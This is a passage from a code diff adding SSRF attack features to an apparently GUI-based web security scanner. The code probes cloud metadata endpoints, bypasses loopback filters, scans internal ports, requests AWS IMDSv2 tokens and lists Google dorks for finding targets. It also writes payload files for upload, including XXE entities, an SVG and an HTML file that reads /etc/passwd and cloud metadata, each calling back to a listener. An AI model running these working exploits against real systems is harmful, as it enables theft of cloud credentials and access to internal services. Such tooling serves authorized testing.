+            for (prov, p, rx), res in zip(cloud, send_all(
+                    u, k, [c[1] for c in cloud], headers=hdrs, timeout=6)):
+                marks = matches(rx, p, res)
+                if marks:
+                    got = True
+                    report("SSRF CONFIRMED", u, where, f"{prov} metadata: {p} returned "
+                           + ", ".join(" ".join(m.split()) for m in marks[:5]))
+                elif prov == "AWS" and not got and \
+                        matches(self.SSRF_IMDSV2_RX, p, res):
+                    got = True
+                    self._ssrf_imdsv2(u, k, where, p, report)
+            if deep and not got and not self.stop_requested:
+                tries = [(n, fill(t)) for n, t in self.SSRF_META_BYPASS] \
+                    if self.ssrf_bypass.get() else []
+                if self.ssrf_bypass.get() and not oast:
+                    tries.append(("302 from our listener",
+                                  make(u, where, "302 to metadata",
+                                       "http://{A}/{P}/r/meta")[1]))
+                if redirect:
+                    tries.append(("target's open redirect",
+                                  chain("http://169.254.169.254/latest/meta-data/")))
+                if self.ssrf_rebind.get():
+                    tries += [("DNS rebinding", self.SSRF_REBIND)] * self.SSRF_REBIND_TRIES
+                for (name, p), res in zip(tries, send_all(
+                        u, k, [t[1] for t in tries], timeout=6)):
+                    if matches(self.SSRF_AWS_RX, p, res) or \
+                            matches(self.SSRF_IMDSV2_RX, p, res):
+                        report("SSRF CONFIRMED", u, where,
+                               f"AWS metadata, filter bypassed with {name}: {p!r}")
+        if not deep or self.stop_requested:
+            return
+
+        # --- local files --- #
+        if self.ssrf_files.get():
+            for (p, rx), res in zip(self.SSRF_FILES, send_all(
+                    u, k, [f[0] for f in self.SSRF_FILES])):
+                if matches(rx, p, res):
+                    report("SSRF CONFIRMED", u, where, f"local file read: {p}")
+
+        # --- loopback / internal services (semi-blind) --- #
+        if not (self.ssrf_bypass.get() or self.ssrf_ports.get()):
+            return
+        closed = f"http://127.0.0.1:{self.SSRF_CLOSED_PORT}/"
+        r1, r2 = send_all(u, k, [closed, closed])
+        if not r1[0] or not self._ssrf_same(r1, closed, r2, closed):
+            return      # page changes by itself: differences would mean nothing
+        if self.ssrf_bypass.get():
+            self._ssrf_loopback(u, k, where, fill, r1, closed, report, send_all)
+        if self.ssrf_ports.get() and not self.stop_requested:
+            self._ssrf_port_scan(u, k, where, r1, closed, report, send_all, matches)
+
+    def _ssrf_loopback(self, u, k, where, fill, ref, closed, report, send_all):
+        """Loopback spellings that get through a filter blocking 127.0.0.1."""
+        port = self.SSRF_LOOP_PORT
+        literal = f"http://127.0.0.1:{port}/"
+        lit = send_all(u, k, [literal])[0]
+        blocked = lit
+        if lit[0] and not self._ssrf_same(lit, literal, ref, closed):
+            # Either 127.0.0.1 is simply reachable, or a filter treats ports
+            # differently; a second closed port tells which.
+            other = "http://127.0.0.1:65534/"
+            if self._ssrf_same(send_all(u, k, [other])[0], other, ref, closed):
+                report("SSRF POSSIBLE", u, where, f"{literal} answers differently from a "
+                                                  "closed port: localhost looks reachable")
+                return
+        names = [(n, fill(t)) for n, t in self.SSRF_LOOPBACK]
+        sent = [t.replace("{port}", str(port)) for _n, t in names]
+        odd = []
+        for (n, t), p, res in zip(names, sent, send_all(u, k, sent)):
+            if res[0] and not self._ssrf_same(res, p, blocked, literal) \
+                    and not self._ssrf_same(res, p, ref, closed):
+                odd.append((n, p, res, t.replace("{port}", str(self.SSRF_CLOSED_PORT))))
+        # Same spelling, closed port: a parse error or a WAF block looks the same
+        # for both, a real connection does not.
+        for (n, p, res, twin), tres in zip(odd, send_all(u, k, [o[3] for o in odd])):
+            if tres[0] and not self._ssrf_same(res, p, tres, twin):
+                report("SSRF POSSIBLE", u, where,
+                       f"loopback filter bypass with {n}: {p} (HTTP {res[0]}) differs "
+                       f"from the same payload on a closed port (HTTP {tres[0]})")
+
+    def _ssrf_port_scan(self, u, k, where, ref, closed, report, send_all, matches):
+        """Common internal ports and gateways, against a closed-port reference."""
+        jobs = [(f"http://127.0.0.1:{port}/", f"{port} ({svc})", rx)
+                for port, svc, rx in self.SSRF_PORTS]
+        for (svc, p, rx), res in zip(self.SSRF_SERVICES, send_all(
+                u, k, [x[1] for x in self.SSRF_SERVICES])):
+            if matches(rx, p, res):
+                report("SSRF CONFIRMED", u, where, f"{svc} answered a command: {p}")
+        first = send_all(u, k, [j[0] for j in jobs])
+        again = []
+        for (p, label, rx), res in zip(jobs, first):
+            if rx and matches(rx, p, res):
+                report("SSRF CONFIRMED", u, where, f"{p} returned a {label} banner")
+            elif res[0] and not self._ssrf_same(res, p, ref, closed):
+                again.append((p, label, "content", res))
+            elif "127.0.0.1" in p and ref[2] < 2 and res[2] > ref[2] + 3:
+                again.append((p, label, "time", res))
+        # Repeat, so one slow or odd answer isn't reported.
+        for (p, label, kind, _old), res in zip(again, send_all(
+                u, k, [a[0] for a in again])):
+            if kind == "content" and res[0] and not self._ssrf_same(res, p, ref, closed):
+                report("SSRF POSSIBLE", u, where, f"{p} {label}: response differs from a "
+                                                  f"closed port (HTTP {res[0]})")
+            elif kind == "time" and res[2] > ref[2] + 3:
+                report("SSRF POSSIBLE", u, where, f"{p} {label}: takes {res[2]:.1f}s, a "
+                                                  f"closed port {ref[2]:.1f}s")
+        # These are judged against the same payload on a closed port: an app that
+        # never fetches, or rejects the format, answers both alike. Lenient port
+        # parsers read "+11211aaa" as 11211.
+        dead = self.SSRF_CLOSED_PORT
+        pairs = [("http://localhost:+11211aaa/", f"http://localhost:+{dead}aaa/",
+                  "11211 (Memcached, malformed port)")]
+        pairs += [(p, f"{p.rstrip('/')}:{dead}/", "private address")
+                  for p in self.SSRF_PRIVATE]
+        got = send_all(u, k, [x for a, b, _l in pairs for x in (a, b)])
+        for (p, twin, label), res, tres in zip(pairs, got[::2], got[1::2]):
+            if res[0] and tres[0] and not self._ssrf_same(res, p, tres, twin):
+                report("SSRF POSSIBLE", u, where, f"{p} {label}: response differs from a "
+                                                  f"closed port (HTTP {res[0]})")
+
+    def _ssrf_imdsv2(self, u, k, where, payload, report):
+        """IMDSv2 refused a plain GET. See whether the app forwards our method and
+        header, which is all it takes to get a session token."""
+        report("SSRF CONFIRMED", u, where, f"AWS metadata reached ({payload}), but IMDSv2 "
+                                           "refuses requests without a token")
+        test = self._set_param(u, k, "http://169.254.169.254/latest/api/token")
+        res = self._ssrf_send(test, method="PUT",
+                              headers=("X-aws-ec2-metadata-token-ttl-seconds: 60",))
+        if res[0] == "200" and re.search(r'(?<![\w-])[\w-]{50,60}==(?!\w)', res[1]):
+            report("SSRF CONFIRMED", u, where, "IMDSv2 token issued: the app forwards PUT "
+                                               "and custom headers")
+
+    def _ssrf_graphql(self, base, w, make, report):
+        """List GraphQL fields taking URL-like arguments. They are only printed:
+        running a mutation could change data on the target."""
+        tref = "type{name kind ofType{name kind ofType{name kind}}}"
+        query = ("{__schema{mutationType{name} queryType{name} types{name fields{name "
+                 f"args{{name {tref}}}}} inputFields{{name {tref}}}}}}}}}")
+        res = self._ssrf_send(base, method="POST", data=json.dumps({"query": query}),
+                              headers=("Content-Type: application/json",), timeout=20,
+                              lower=False)
+        try:
+            schema = json.loads(res[1].partition("\n\n")[2])["data"]["__schema"]
+            types = {t["name"]: t for t in schema["types"]}
+        except (ValueError, KeyError, TypeError):
+            self.append(w, f"[*] {base}: GraphQL introspection not available.\n")
+            return
+        rx = re.compile(r'ur[il]|webhook|endpoint|callback|link', re.I)
+
+        def named(t):
+            while t and not t.get("name"):
+                t = t.get("ofType")
+            return (t or {}).get("name", "")
+        for op, root in (("mutation", "mutationType"), ("query", "queryType")):
+            fields = (types.get((schema.get(root) or {}).get("name")) or {}).get("fields")
+            for f in fields or []:
+                for a in f.get("args") or []:
+                    inner = types.get(named(a["type"]), {}).get("inputFields") or []
+                    for n in ([a["name"]] if rx.search(a["name"]) else []) + \
+                            [f"{a['name']}.{x['name']}" for x in inner
+                             if rx.search(x["name"])]:
+                        _tok, p = make(base, f"GraphQL {op} {f['name']}({n})", "GraphQL",
+                                       "http://{A}/{P}")
+                        report("SSRF CANDIDATE", base, f"GraphQL {op}",
+                               f"{f['name']}({n}): send it by hand with {p}")
+
+    # ---- SSRF: Google dorks + where to look ---- #
+    SSRF_DORKS = (
+        'inurl:"url="', 'inurl:"redirect="', 'inurl:"?next=http"', 'inurl:"img_url="',
+        'inurl:"load.php?url="', 'inurl:"api.php?url="', 'inurl:"fetch?uri="',
+        'inurl:"file=http"', 'inurl:"src=http"', 'inurl:"devUrl="', 'inurl:"returnUrl="',
+        'inurl:"/redirect?target="', 'inurl:"/api/load?uri="', 'inurl:"?open=http"',
+        'inurl:"proxy?path="', 'inurl:"?data=http"', 'inurl:"external?link="',
+        'inurl:"endpoint=http"', 'inurl:"external?url="', 'inurl:"src=http" filetype:xml',
+        'inurl:"url=" filetype:pdf', 'inurl:"callbackUrl=http"',
+        'inurl:"?background=http"', 'inurl:"?continue=http"',
+        'inurl:"?referenceUrl=http"')
+    SSRF_DORK_GROUP = 8     # dorks per combined query (Google caps query length)
+
+    # (feature, what to test, regex on the words of a URL's path + param names)
+    SSRF_FEATURES = (
+        ("Webhooks & integrations", "Replace the callback URL with your OAST/listener URL.",
+         r'webhooks?|hooks?|integrations?|notif(?:y|ications?)|zapier|slack'),
+        ("File & data import by URL", "Import from 127.0.0.1 or a cloud metadata address.",
+         r'imports?|feeds?|rss|csv|ical|calendars?|openapi|swagger|sync'),
+        ("PDF & document generators", "Upload pdf.html: do embedded resources get fetched?",
+         r'pdf|reports?|invoices?|export|print|render|convert(?:er)?|generate|wkhtmltopdf'),
+        ("Image & avatar upload by URL", "Try file://, internal IPs and metadata URLs.",
+         r'avatars?|images?|img|photos?|pictures?|thumb(?:nail)?s?|logo|resize'),
+        ("Link previews & unfurlers", "Point it at your own endpoint, then internal services.",
+         r'previews?|unfurl|oembed|embed|opengraph|og|link|scrape|fetch|screenshot'),
+        ("Video processors & transcoders", "Upload video.m3u8 pointing at your callback.",
+         r'videos?|media|transcod(?:e|er|ing)|ffmpeg|stream|hls|m3u8'),
+        ("API gateways & reverse proxies", "Can the routing parameter/header reach "
+                                           "internal hosts?",
+         r'proxy|gateway|forward|relay|upstream|route|backend|tunnel'),
+        ("OAuth & SSO callbacks", "Check URL validation and whether redirects are followed.",
+         r'oauth2?|sso|saml|oidc|callback|authorize|redirect(?:uri|url)?'),
+        ("Email sending (HTML)", "Put the image from email.html in the message body.",
+         r'e?mails?|newsletters?|smtp|templates?|sendmail|invites?'),
+    )
+
+    @classmethod
+    def _ssrf_feature_match(cls, url, rx):
+        """Whole-word match on the path and parameter names. Values are ignored
+        (utm_source=email is no email feature) and camelCase is split."""
+        parts = urlsplit(url)
+        if re.search(r'\.(?:png|jpe?g|gif|svg|ico|css|js|woff2?|ttf|webp)$',
+                     parts.path, re.I):
+            return False
+        text = " ".join([parts.path] + [k for k, _v in parse_qsl(
+            parts.query, keep_blank_values=True)])
+        words = re.findall(r'[a-z]+\d*', re.sub(r'([a-z])([A-Z])', r'\1 \2', text).lower())
+        return any(re.fullmatch(rx, word) for word in words)
+
+    @classmethod
+    def _ssrf_dork_queries(cls, domain, dorks, combine):
+        """Full Google queries for the picked dorks, optionally OR-ed in groups."""
+        site = f"site:*.{domain}"
+        if not combine:
+            return [f"{site} {d}" for d in dorks]
+        n = cls.SSRF_DORK_GROUP
+        return [f"{site} (" + " OR ".join(f"({d})" if " " in d else d
+                                          for d in dorks[i:i + n]) + ")"
+                for i in range(0, len(dorks), n)]
+
+    def _ssrf_guess_domain(self):
+        """Domain to prefill: the current target, else the first SSRF URL's host."""
+        first = next(iter(self._lines_from(self.ssrf_input)), "")
+        for v in (self.domain_entry.get(), self.state.get("target") or "",
+                  urlsplit(first).hostname or ""):
+            v = re.sub(r'^(?:https?://)?(?:\*\.)?(?:www\.)?', '', v.strip().lower())
+            v = v.split("/")[0].split(":")[0]
+            if is_domain(v):
+                return v
+        return ""
+
+    def open_ssrf_dorks(self):
+        import webbrowser
+        t = THEMES[self.theme_name]
+        win = tk.Toplevel(self.master)
+        win.title("SSRF — Google dorks & where to look")
+        win.geometry("900x620")
+        win.configure(bg=t["bg"])
+        nb = ttk.Notebook(win)
+        nb.pack(fill="both", expand=True, padx=8, pady=8)
+
+        # --- dorks --- #
+        tab = ttk.Frame(nb, padding=8)
+        nb.add(tab, text="Google dorks")
+        top = ttk.Frame(tab)
+        top.pack(fill="x")
+        ttk.Label(top, text="Domain:").pack(side="left")
+        domain = ttk.Entry(top, width=36)
+        domain.insert(0, self._ssrf_guess_domain())
+        domain.pack(side="left", padx=4)
+        combine = tk.BooleanVar(value=False)
+        ttk.Checkbutton(top, text=f"Combine with OR ({self.SSRF_DORK_GROUP} per search)",
+                        variable=combine).pack(side="left", padx=8)
+        ttk.Label(tab, text="Click, Ctrl-click or Shift-click to pick; with none picked, "
+                            "all are used. Opens in your own browser.").pack(
+            anchor="w", pady=(6, 2))
+        wrap = ttk.Frame(tab)
+        wrap.pack(fill="both", expand=True)
+        box = tk.Listbox(wrap, selectmode="extended", font=("Courier New", 10),
+                         bg=t["text_bg"], fg=t["text_fg"], relief=tk.FLAT,
+                         selectbackground=t["accent"], selectforeground="#ffffff",
+                         exportselection=False)
+        box.pack(side="left", fill="both", expand=True)
+        sb = ttk.Scrollbar(wrap, command=box.yview)
+        sb.pack(side="right", fill="y")
+        box["yscrollcommand"] = sb.set
+
+        def refresh(_event=None):
+            picked = box.curselection()
+            box.delete(0, tk.END)
+            for d in self.SSRF_DORKS:
+                box.insert(tk.END, f"site:*.{domain.get().strip() or 'target.com'} {d}")
+            for i in picked:
+                box.selection_set(i)
+        domain.bind("<KeyRelease>", refresh)
+        refresh()
+
+        def queries():
+            d = domain.get().strip().lower()
+            if not is_domain(d):
+                messagebox.showwarning("Domain", "Enter a domain, e.g. example.com",
+                                       parent=win)
+                return []
+            return self._ssrf_dork_queries(
+                d, [self.SSRF_DORKS[i] for i in box.curselection()]
+                or list(self.SSRF_DORKS), combine.get())
+
+        def open_picked():
+            qs = queries()
+            if len(qs) > 5 and not messagebox.askyesno(
+                    "Open searches", f"This opens {len(qs)} browser tabs, and Google may "
+                    "show a CAPTCHA. Continue?\n\nTip: 'Combine with OR' needs fewer tabs.",
+                    parent=win):
+                return
+            for i, q in enumerate(qs):      # spaced out: a burst trips the CAPTCHA
+                self.master.after(i * 1200, lambda q=q: webbrowser.open_new_tab(
+                    "https://www.google.com/search?q=" + quote(q, safe="")))
+
+        def copy_picked():
+            qs = queries()
+            if qs:
+                self.master.clipboard_clear()
+                self.master.clipboard_append("\n".join(qs))
+                self.update_status(f"Copied {len(qs)} dork(s).")
+        bar = ttk.Frame(tab)
+        bar.pack(fill="x", pady=(8, 0))
+        ttk.Button(bar, text="Open in browser", command=open_picked).pack(side="left")
+        ttk.Button(bar, text="Copy", command=copy_picked).pack(side="left", padx=6)
+
+        # --- features --- #
+        tab2 = ttk.Frame(nb, padding=8)
+        nb.add(tab2, text="Where to look")
+        pool = list(dict.fromkeys(u for u in [*self._lines_from(self.ssrf_input),
+                                              *(self.state.get("urls") or []),
+                                              *(self.state.get("live_urls") or [])]
+                                  if is_url(u)))
+        found = {name: [u for u in pool if self._ssrf_feature_match(u, rx)]
+                 for name, _test, rx in self.SSRF_FEATURES}
+        ttk.Label(tab2, text=f"Features that fetch URLs, matched by name against your "
+                             f"{len(pool)} collected URL(s). Pick rows to load their URLs "
+                             "into the SSRF box.", wraplength=850).pack(anchor="w",
+                                                                        pady=(0, 6))
+        tree = ttk.Treeview(tab2, columns=("feature", "n", "test"), show="headings",
+                            height=len(self.SSRF_FEATURES))
+        for col, label, width in (("feature", "Feature", 230), ("n", "URLs", 55),
+                                  ("test", "What to test", 540)):
+            tree.heading(col, text=label)
+            tree.column(col, width=width, stretch=col == "test", anchor="w")
+        for name, test, _rx in self.SSRF_FEATURES:
+            tree.insert("", tk.END, iid=name, values=(name, len(found[name]), test))
+        tree.pack(fill="x")
+        shown = tk.Text(tab2, height=8, wrap=tk.NONE, font=("Courier New", 10),
+                        state="disabled", bg=t["text_bg"], fg=t["text_fg"], relief=tk.FLAT)
+        shown.pack(fill="both", expand=True, pady=6)
+
+        def picked_urls():
+            return list(dict.fromkeys(u for n in tree.selection() for u in found[n]))
+
+        def show(_event=None):
+            shown.config(state="normal")
+            shown.delete("1.0", tk.END)
+            shown.insert("1.0", "\n".join(picked_urls()) or "No matching URLs.")
+            shown.config(state="disabled")
+        tree.bind("<<TreeviewSelect>>", show)
+
+        def load():
+            have = set(self._lines_from(self.ssrf_input))
+            new = [u for u in picked_urls() if u not in have]
+            if new:
+                old = self.ssrf_input.get("1.0", tk.END).strip()
+                self.ssrf_input.delete("1.0", tk.END)
+                self.ssrf_input.insert("1.0", "\n".join(([old] if old else []) + new))
+            self.update_status(f"Added {len(new)} URL(s) to the SSRF box.")
+        ttk.Button(tab2, text="Add their URLs to the SSRF box", command=load).pack(
+            anchor="w")
+        return win
+
+    # ---- upload payload files ---- #
+    def start_ssrf_payloads(self):
+        self._launch(self.run_ssrf_payloads, self.outputs["ssrf"], ())
+
+    def run_ssrf_payloads(self):
+        """Write files for upload/convert features. With the built-in listener it
+        then stays up, showing hits, until Stop is pressed."""
+        w = self.outputs["ssrf"]
+        names = {}
+
+        def live(tok, info):
+            if tok in names:
+                level = "CHECK SOURCE" if names[tok] == "email.html" else "SSRF CONFIRMED"
+                self.append(w, f"  [{level}] {names[tok]}  callback {info}\n")
+        cb = self._ssrf_callback(w, live)
+        if cb is None:
+            return
+        srv, _hits, _oast, endpoint = cb
+        try:
+            d = os.path.join(self.state["outdir"] or self._new_outdir("ssrf-payloads"),
+                             "ssrf_payloads")
+            os.makedirs(d, exist_ok=True)
+            meta = "http://169.254.169.254/latest/meta-data/"
+            svg = ('<svg xmlns="http://www.w3.org/2000/svg" '
+                   'xmlns:xlink="http://www.w3.org/1999/xlink" width="200" height="200">\n'
+                   '  <image xlink:href="{U}" height="200" width="200"/>\n</svg>\n')
+            files = {
+                "callback.svg": svg,
+                "metadata.svg": svg.replace("{U}", meta),
+                "xxe.xml": '<?xml version="1.0"?>\n<!DOCTYPE r [ <!ENTITY x SYSTEM "{U}"> '
+                           ']>\n<r>&x;</r>\n',
+                "xxe.svg": '<?xml version="1.0"?>\n<!DOCTYPE svg [ <!ENTITY x SYSTEM '
+                           '"{U}"> ]>\n<svg xmlns="http://www.w3.org/2000/svg" '
+                           'width="400" height="50"><text y="20">&x;</text></svg>\n',
+                "pdf.html": '<iframe src="{U}" width="800" height="200"></iframe>\n'
+                            '<iframe src="file:///etc/passwd" width="800" height="600">'
+                            f'</iframe>\n<iframe src="{meta}" width="800" height="600">'
+                            '</iframe>\n<script>\nvar x = new XMLHttpRequest();\n'
+                            f"x.open('GET', '{meta}', false);\nx.send();\n"
+                            'document.write(x.responseText);\n</script>\n',
+                "email.html": '<p>Hello</p>\n<img src="{U}" width="1" height="1" alt="">\n',
+                "video.m3u8": '#EXTM3U\n#EXT-X-MEDIA-SEQUENCE:0\n#EXTINF:1.0\n{U}\n'
+                              '#EXT-X-ENDLIST\n',
+            }
+            with open(os.path.join(d, "tokens.txt"), "a", encoding="utf-8") as tf:
+                for name, text in files.items():
+                    if "{U}" in text:
+                        tok = self._rand_token()
+                        auth, path = endpoint(tok)
+                        names[tok] = name
+                        tf.write(f"{tok}\t{name}\n")
+                        text = text.replace("{U}", f"http://{auth}/{path}")
+                    with open(os.path.join(d, name), "w", encoding="utf-8") as f:
+                        f.write(text)
+            self.append(w, f"[+] Payload files -> {d}\n    SVG: image/avatar uploads · "
+                           "XXE: XML, SVG, RSS, SOAP, SAML · pdf.html: HTML-to-PDF · "
+                           "video.m3u8: video converters · email.html: HTML email "
+                           "bodies (a hit from the recipient's mail app is not SSRF)\n    metadata.svg has no "
+                           "callback: look at the rendered image.\n")
+            if srv:
+                self.append(w, "[*] Upload them now. The listener stays up until you "
+                               "press Stop.\n")
+                self.update_status("SSRF listener waiting for upload callbacks ...")
+                while not self.stop_requested:
+                    time.sleep(0.3)
+            else:
+                self.append(w, "[*] Watch your OAST client; tokens.txt says which file "
+                               "each token belongs to.\n")
+        finally:
+            if srv:
+                srv.shutdown()
+                srv.server_close()
+        self.update_status("SSRF payloads done.")
 
     # ---- Secrets (gitleaks + trufflehog) ---- #
     def _build_secrets_subtab(self, nb):
